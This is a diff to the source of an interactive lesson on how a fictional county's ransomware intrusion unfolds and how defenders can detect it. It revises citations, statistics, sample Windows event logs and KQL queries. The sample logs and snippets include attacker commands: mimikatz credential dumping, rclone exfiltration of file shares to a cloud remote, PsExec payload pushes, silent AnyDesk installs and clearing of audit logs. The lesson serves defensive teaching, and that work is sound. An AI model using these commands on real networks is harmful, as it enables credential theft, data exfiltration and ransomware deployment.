@@ -9,8 +9,8 @@ LESSON({
   keyPoints: [
     'A typical ransomware intrusion is a chain of ordinary steps: log in with a stolen password, explore, steal an administrator\'s credentials, take over the domain, copy data out, destroy backups, then encrypt; most steps use tools that IT staff also use[^akira].',
     'Attackers move fast: in Sophos\'s 2025 cases the median [[dwell]] was 3 days, and attackers went after [[ad]] a median 3.4 hours after getting in[^sophos].',
-    '[[mfa|MFA]] on remote access stops the most common opening move outright; most other defenses only raise an alarm, so the outcome depends on how fast someone acts on it.',
-    'Every stage leaves evidence (VPN logs, Windows events such as 4624, 4662, 4720, 7045 and 1102, firewall volumes), but only in logs that were switched on and copied off the machine before the attacker clears them[^mscmd].',
+    '[[mfa|MFA]] on remote access stops logins with stolen passwords, the leading root cause in Sophos\'s 2025 cases, though not exploits of the gateway itself; most other defenses only raise an alarm that someone must act on in time[^sophos].',
+    'Every stage leaves evidence (VPN logs, Windows events such as 4624, 4662, 4720, 7045 and 1102, firewall volumes), but only in logs that were switched on and copied off the machine before the attacker clears them[^ms4624][^ms4662][^jpcert][^mscmd].',
     'Detections written for behavior ([[ttp|TTPs]]), such as "a process read LSASS memory", cost the attacker far more to evade than blocklists of IP addresses or file hashes[^pyramid].',
   ],
   defs: {
@@ -51,14 +51,17 @@ LESSON({
     akira: { t: '#StopRansomware: Akira Ransomware (AA24-109A)', by: 'CISA, FBI and partners', d: '2025-11-13', u: 'https://www.cisa.gov/news-events/cybersecurity-advisories/aa24-109a' },
     sophos: { t: 'Nowhere, man: The 2026 Active Adversary Report', by: 'Sophos', d: '2026-02-24', u: 'https://www.sophos.com/en-us/blog/2026-sophos-active-adversary-report' },
     mtrends: { t: 'M-Trends 2026, Executive Edition', by: 'Google Threat Intelligence (Mandiant)', d: '2026-03-23', u: 'https://services.google.com/fh/files/misc/m-trends-2026-executive-edition-en.pdf' },
+    mtblog: { t: 'M-Trends 2026: Data, Insights, and Strategies From the Frontlines', by: 'Google Cloud (Jurgen Kutscher)', d: '2026-03-23', u: 'https://cloud.google.com/blog/topics/threat-intelligence/m-trends-2026' },
     dbir: { t: '2026 Data Breach Investigations Report', by: 'Verizon', d: '2026-05-19', u: 'https://www.verizon.com/business/resources/Te3f/reports/2026-dbir-data-breach-investigations-report.pdf' },
-    asa: { t: 'Cisco Secure Firewall ASA Series Syslog Messages', by: 'Cisco', d: '2026-11-26', u: 'https://www.cisco.com/c/en/us/td/docs/security/asa/syslog/asa-syslog/syslog-messages-101001-to-199021.html' },
+    asa: { t: 'Cisco Secure Firewall ASA Series Syslog Messages 101001 to 199021', by: 'Cisco', d: '2026-11-26', u: 'https://www.cisco.com/c/en/us/td/docs/security/asa/syslog/asa-syslog/syslog-messages-101001-to-199021.html' },
+    asa722: { t: 'Cisco Secure Firewall ASA Series Syslog Messages 722001 to 776020', by: 'Cisco', d: '2026-11-26', u: 'https://www.cisco.com/c/en/us/td/docs/security/asa/syslog/asa-syslog/syslog-messages-722001-to-776020.html' },
     ms4624: { t: '4624(S): An account was successfully logged on', by: 'Microsoft Learn', u: 'https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4624' },
     ms4662: { t: '4662(S, F): An operation was performed on an object', by: 'Microsoft Learn', d: '2021-09-07', u: 'https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4662' },
     msrepl: { t: 'DS-Replication-Get-Changes-All extended right', by: 'Microsoft Learn', u: 'https://learn.microsoft.com/en-us/windows/win32/adschema/r-ds-replication-get-changes-all' },
     mscmd: { t: 'Command line process auditing', by: 'Microsoft Learn', d: '2025-05-12', u: 'https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/component-updates/command-line-process-auditing' },
     mslsa: { t: 'Configure added LSA protection', by: 'Microsoft Learn', d: '2025-03-26', u: 'https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/configuring-additional-lsa-protection' },
     jpcert: { t: 'Detecting Lateral Movement through Tracking Event Logs', by: 'JPCERT/CC', d: '2017-06-12', u: 'https://www.jpcert.or.jp/english/pub/sr/20170612ac-ir_research_en.pdf' },
+    srguide: { t: '#StopRansomware Guide', by: 'CISA, FBI, NSA and MS-ISAC', d: '2023-10', u: 'https://www.cisa.gov/stopransomware/ransomware-guide' },
     t1003: { t: 'OS Credential Dumping: LSASS Memory (T1003.001)', by: 'MITRE ATT&CK', u: 'https://attack.mitre.org/techniques/T1003/001/' },
     attackv: { t: 'Enterprise Tactics (ATT&CK v20)', by: 'MITRE ATT&CK', d: '2026-10-13', u: 'https://attack.mitre.org/tactics/enterprise/' },
     attackupd: { t: 'ATT&CK v19 release notes', by: 'MITRE ATT&CK', d: '2026-04-28', u: 'https://attack.mitre.org/resources/updates/updates-april-2026/' },
@@ -115,7 +118,7 @@ LESSON({
 2026-12-12T08:04:22Z FS01 7045 ServiceName=PSEXESVC ImagePath=%SystemRoot%\PSEXESVC.exe AccountName=LocalSystem
 2026-12-13T04:04:10Z FS01 4688 SubjectUserName=itadmin CommandLine="rclone.exe copy \\FS01\HR mega:alder-hr --transfers 16 --max-age 3y -q"
 2026-12-13T18:09:45Z BK01 1102 SubjectUserName=itadmin (the audit log was cleared)
-2026-12-14T06:04:33Z FS01 4688 SubjectUserName=SYSTEM NewProcessName=C:\Windows\svc64.exe`;
+2026-12-14T06:04:33Z FS01 4688 SubjectUserSid=S-1-5-18 SubjectUserName=FS01$ NewProcessName=C:\Windows\svc64.exe`;
 
     // ============================================================ chapter 1
     ch('The whole intrusion in 52 hours');
@@ -237,7 +240,7 @@ else:
         const miss = EV.filter((e) => !seen(s, e)).map((e) => e[3]);
         return { seen: EV.length - miss.length, blind: miss.length ? 'Blind spots: ' + miss.join(', ') + '.' : 'Every stage is visible, so the story can be rebuilt end to end.' };
       },
-      cap: '{blind} Sophos found missing logs in many of its 2025 cases, often because firewalls kept only 7 days, or even 24 hours[^sophos].',
+      cap: '{blind} Missing logs were the second most common contributing problem in Sophos\'s 2025 cases, and losses to short retention doubled from the year before, mostly at firewalls that kept 7 days of logs by default, or even 24 hours[^sophos].',
       draw: (f, s) => Table([['Stage', 'Evidence', 'Seen?'], ...EV.map((e) => [e[0], e[1], seen(s, e) ? 'yes' : 'no'])], { colW: [116, 254, 56], hi: Object.fromEntries(EV.map((e, i) => [i + 1, seen(s, e) ? 'blu' : ''])) }),
       art: { title: 'Turn on command lines in 4688 (run as administrator; across a domain, set by Group Policy)', lang: 'sh', body: String.raw`auditpol /set /subcategory:"Process Creation" /success:enable
 reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit" /v ProcessCreationIncludeCmdLine_Enabled /t REG_DWORD /d 1 /f` },
@@ -275,7 +278,7 @@ reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit" /
     // ============================================================ chapter 2
     ch('Hour 0: one password, no second factor');
     st({
-      text: 'The password usually comes from someone else\'s crime: Verizon found that 73% of ransomware victims had passwords exposed by an [[infostealer]] or a leak in the year before the attack, and that 44% of the access that [[iab|brokers]] sell is [[vpn]] access[^dbir].',
+      text: 'The password often comes from someone else\'s crime: Verizon found that 73% of ransomware victims had an [[infostealer]] infection or credential leak in the year before they were named as victims, and that 44% of [[iab|access-broker]] offers with a known connection type were for [[vpn]] access[^dbir].',
       title: 'How jlee\'s VPN password reached the attacker (example)',
       frames: [
         { cap: 'Months earlier: jlee\'s home computer runs an infostealer hidden in a pirated program. It copies every password saved in her browser, including the county VPN password (T1555.003).', hl: [0, 1, 2, 3], ms: 3000 },
@@ -329,7 +332,7 @@ vpn
     });
 
     st({
-      text: 'With [[mfa]] on the [[vpn|VPN]], the stolen password gets the attacker only as far as a prompt on jlee\'s phone, which she never approves, so the attack ends at hour 0[^asa].',
+      text: 'With [[mfa]] on the [[vpn|VPN]], the stolen password gets the attacker only as far as a prompt on jlee\'s phone, which she never approves, so the attack ends at hour 0[^asa][^asa722].',
       title: 'The same login, with and without a second factor',
       state: { mfa: false },
       controls: [{ k: 'mfa', type: 'toggle', label: 'Require MFA on the VPN' }],
@@ -384,8 +387,8 @@ vpn
       state: { study: 'mandiant' },
       controls: [{ k: 'study', type: 'choice', label: 'Study', options: [['mandiant', 'Mandiant 2026'], ['verizon', 'Verizon 2026'], ['sophos', 'Sophos 2026']] }],
       cap: (s) => ({
-        mandiant: 'Mandiant, investigations in 2025. In ransomware cases alone, "prior compromise" (access left by an earlier intruder) led, at 30%[^mtrends].',
-        verizon: 'Verizon, 20,023 breaches. Exploitation rose from 20% to 31% and passed credential abuse for the first time in the report\'s 19 years[^dbir].',
+        mandiant: 'Mandiant, investigations in 2025. "Prior compromise" (access left by an earlier intruder) came third overall, at 10%, but first in ransomware cases, at 30%[^mtrends][^mtblog].',
+        verizon: 'Verizon, 20,023 breaches (not counting errors and misuse). Exploitation rose from 20% to 31% and passed credential abuse, previously the most common way in[^dbir].',
         sophos: 'Sophos, 661 cases, by root cause rather than first step. 59% of the cases involved a lack of MFA[^sophos].',
       }[s.study]),
       draw: (f, s) => Split(STUDY[s.study], { width: 470, stagger: true }),
@@ -448,7 +451,7 @@ mimikatz # sekurlsa::logonpasswords
     });
 
     st({
-      text: 'Three settings decide what the attacker can take from jlee\'s desktop: removing her local administrator rights, turning on [[lsaprot]], and giving the help desk a separate account that cannot sign in to [[dc|domain controllers]][^mslsa].',
+      text: 'Three settings decide what the attacker can take from jlee\'s desktop: removing her local administrator rights, turning on [[lsaprot]], and giving the help desk a separate account that cannot sign in to [[dc|domain controllers]][^srguide][^mslsa].',
       title: 'Switch the settings and follow the attempt',
       state: { notAdmin: false, ppl: false, tier: false },
       controls: [
@@ -550,7 +553,7 @@ mimikatz # sekurlsa::logonpasswords
         { cap: 'Hour 6 (Sat 00:04): PsExec installs a service on FS01 and runs commands as SYSTEM. FS01 logs 7045, a new service named PSEXESVC[^jpcert].', hl: [0], ms: 3000 },
         { cap: 'Hour 9: remote desktop from PKS-WS-114 (10.20.31.114) to BK01, the backup server, as itadmin (4624, type 10).', hl: [1], ms: 2800 },
         { cap: 'Hour 11: AnyDesk is installed on FS01 (T1219.002). It connects out through AnyDesk\'s servers, so it keeps working if the county turns off the VPN. Sophos found AnyDesk the most abused remote access tool in its 2025 cases[^sophos].', hl: [2], ms: 3400 },
-        { cap: 'Hours 12 to 24: the same PsExec pattern reaches 40 more servers, and each logs its own 7045.', hl: [3], ms: 2800 },
+        { cap: 'Hours 12 to 24: the same PsExec pattern reaches 41 more servers, BK01 among them, and each logs its own 7045.', hl: [3], ms: 2800 },
       ],
       draw: (f) => Net({
         nodes: {
@@ -564,7 +567,7 @@ mimikatz # sekurlsa::logonpasswords
           { a: 'ws', b: 'fs', label: 'PsExec', cls: 'acc', pkt: f === 0 ? 0.5 : null },
           f >= 1 && { a: 'ws', b: 'bk', label: 'RDP', cls: 'acc', pkt: f === 1 ? 0.5 : null },
           f >= 2 && { a: 'fs', b: 'any', label: 'AnyDesk', cls: 'acc', both: true, pkt: f === 2 ? 0.5 : null },
-          f >= 3 && { a: 'ws', b: 'srv', label: 'PsExec', cls: 'acc', pkt: f === 3 ? 0.6 : null, lpos: 0.7 },
+          f >= 3 && { a: 'ws', b: 'srv', label: 'PsExec', cls: 'acc', pkt: f === 3 ? 0.6 : null, lpos: 0.86 },
         ].filter(Boolean),
         zones: [{ from: [1, 0], to: [2, 2], label: 'county network' }],
       }, { cw: 146, rh: 112 }),
@@ -574,7 +577,7 @@ mimikatz # sekurlsa::logonpasswords
         body: String.raw`2026-12-12T08:04:22Z FS01 System 7045 ServiceName=PSEXESVC ImagePath=%SystemRoot%\PSEXESVC.exe StartType=demand start AccountName=LocalSystem
 2026-12-12T11:04:10Z BK01 Security 4624 TargetUserName=itadmin LogonType=10 IpAddress=10.20.31.114
 2026-12-12T13:15:37Z FS01 Security 4688 SubjectUserName=itadmin CommandLine="C:\ProgramData\AnyDesk.exe --install C:\ProgramData\AnyDesk --start-with-win --silent"
-2026-12-12T14:20:05Z FIN-APP01 System 7045 ServiceName=PSEXESVC ImagePath=%SystemRoot%\PSEXESVC.exe (39 more servers by 2026-12-13T02:00Z)`,
+2026-12-12T14:20:05Z FIN-APP01 System 7045 ServiceName=PSEXESVC ImagePath=%SystemRoot%\PSEXESVC.exe (40 more servers, BK01 among them, by 2026-12-13T02:00Z)`,
       },
     });
 
@@ -653,7 +656,7 @@ rclone.exe copy \\FS01\Finance mega:alder-fin --transfers 16 --max-age 3y --igno
         title: 'Evidence from Sunday night (example, UTC)',
         lang: 'log',
         body: String.raw`2026-12-14T06:04:02Z PKS-WS-114 4688 SubjectUserName=itadmin CommandLine="PsExec64.exe @C:\ProgramData\hosts.txt -accepteula -s -d -c C:\ProgramData\svc64.exe"
-2026-12-14T06:04:33Z FIN-DB01 4688 SubjectUserName=SYSTEM NewProcessName=C:\Windows\svc64.exe
+2026-12-14T06:04:33Z FIN-DB01 4688 SubjectUserSid=S-1-5-18 SubjectUserName=FIN-DB01$ NewProcessName=C:\Windows\svc64.exe
 2026-12-14T06:04:35Z FIN-DB01 4688 ParentProcessName=C:\Windows\svc64.exe CommandLine="net stop MSSQLSERVER /y"
 2026-12-14T06:09:50Z FS01 file created: \\FS01\HR\README_ALDER.txt`,
       },
@@ -704,8 +707,8 @@ for host, ts, what in sorted(events, key=lambda e: to_utc(e[1])):
       { t: 'Fri 18:04', s: 'The session came from 203.0.113.77, a rented server (113039)', sub: 'jlee was at home, so her password was stolen.', w: '203.0.113.77, the attacker\'s rented server' },
     ];
     const BQ = [
-      'DeviceFileEvents\n| where FileName == "README_ALDER.txt"\n| summarize first_note = min(Timestamp) by DeviceName\n| order by first_note asc',
-      'SecurityEvent\n| where EventID == 4688 and NewProcessName endswith "svc64.exe"\n| summarize first_run = min(TimeGenerated) by Computer, SubjectUserName\n| order by first_run asc',
+      'SecurityEvent\n| where EventID == 4688 and NewProcessName endswith "svc64.exe"\n| summarize first_run = min(TimeGenerated) by Computer\n| order by first_run asc',
+      'SecurityEvent\n| where EventID == 4688 and CommandLine has "svc64.exe"\n| project TimeGenerated, Computer, SubjectUserName, CommandLine\n| order by TimeGenerated asc',
       'SecurityEvent\n| where EventID == 4720 and TargetUserName == "itadmin"\n| project TimeGenerated, Computer, SubjectUserName',
       'SecurityEvent\n| where EventID == 4624 and TargetUserName == "adm_rgarcia"\n| project TimeGenerated, Computer, LogonType, IpAddress, AuthenticationPackageName',
       'Syslog\n| where SyslogMessage has "%ASA-6-722051" and SyslogMessage has "<10.20.250.14>"\n| project TimeGenerated, SyslogMessage',
@@ -813,7 +816,7 @@ for host, ts, what in sorted(events, key=lambda e: to_utc(e[1])):
       ['Hash values', 'trivial', 'the SHA-256 of svc64.exe. Rebuilding the file changes it.'],
     ];
     st({
-      text: 'The [[pyramid]] ranks indicators by how much it hurts the attacker when defenders detect them: a new [[ipaddr|IP address]] is trivial to get, while a new way to steal passwords is tough to invent[^pyramid].',
+      text: 'The [[pyramid]] ranks indicators by how much it hurts the attacker when defenders detect them: a new [[ipaddr|IP address]] is easy to get, while a new way to steal passwords is tough to invent[^pyramid].',
       title: 'Indicators from the Alder case; click a level',
       state: { lvl: 0 },
       calc: (s) => ({ pName: PYR[s.lvl][0], pPain: PYR[s.lvl][1], pCase: PYR[s.lvl][2] }),
